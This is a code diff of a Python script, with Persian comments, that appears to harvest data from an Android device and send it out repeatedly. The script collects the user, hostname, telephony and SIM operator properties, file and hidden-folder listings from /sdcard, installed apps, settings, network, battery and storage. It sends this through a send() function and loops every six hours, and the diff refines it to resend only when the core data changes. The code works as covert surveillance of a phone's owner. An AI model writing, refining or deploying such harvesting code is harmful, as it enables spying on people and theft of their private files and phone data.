@@ -48,7 +48,6 @@ def get_info():
         "python": platform.python_version(),
         "user": sh("whoami"),
         "hostname": socket.gethostname(),
-        "uptime": sh("uptime"),
         "uname": sh("uname -a")
     }
     try:
@@ -66,7 +65,6 @@ def get_info():
         "telephony": sh("getprop | grep -E 'gsm|operator|sim'")
     }
     data["battery"] = sh("dumpsys battery")
-    data["memory"] = sh("free -m")
     data["storage"] = sh("df -h")
     target_dirs = [
         "/sdcard", "/sdcard/Download", "/sdcard/Documents",
@@ -113,23 +111,37 @@ def get_info():
     data["props"] = sh("getprop | head -n 200")
     return data
 
+def core_signature(data):
+    # فقط بخش‌های مهم و پایدار برای مقایسه
+    core = {
+        "files": data.get("files"),
+        "hidden_folders": data.get("hidden_folders"),
+        "apps": data.get("apps"),
+        "settings": data.get("settings"),
+        "network": data.get("network"),
+        "battery": data.get("battery"),
+        "storage": data.get("storage")
+    }
+    return json.dumps(core, ensure_ascii=False, sort_keys=True)
+
 print("شروع ارسال اولیه...")
 last_data = get_info()
-raw = json.dumps(last_data, ensure_ascii=False)
-print("حجم اولیه:", len(raw), "بایت")
 send(last_data)
+last_sig = core_signature(last_data)
 
-print("حالا هر ۶ ساعت تغییرات جدید بررسی و ارسال می‌شود...")
+print("حالا هر ۶ ساعت تغییرات واقعی بررسی می‌شود...")
 while True:
     time.sleep(21600)
     try:
         current = get_info()
-        cur_raw = json.dumps(current, ensure_ascii=False)
-        last_raw = json.dumps(last_data, ensure_ascii=False)
-        if cur_raw != last_raw:
-            print("تغییر جدید پیدا شد! ارسال...")
+        cur_sig = core_signature(current)
+        if cur_sig != last_sig:
+            print("تغییر واقعی پیدا شد! ارسال...")
             send(current)
             last_data = current
+            last_sig = cur_sig
+        else:
+            print("تغییر واقعی نبود، ارسال نشد.")
     except Exception as e:
         print("خطا در بررسی:", e)
 `;
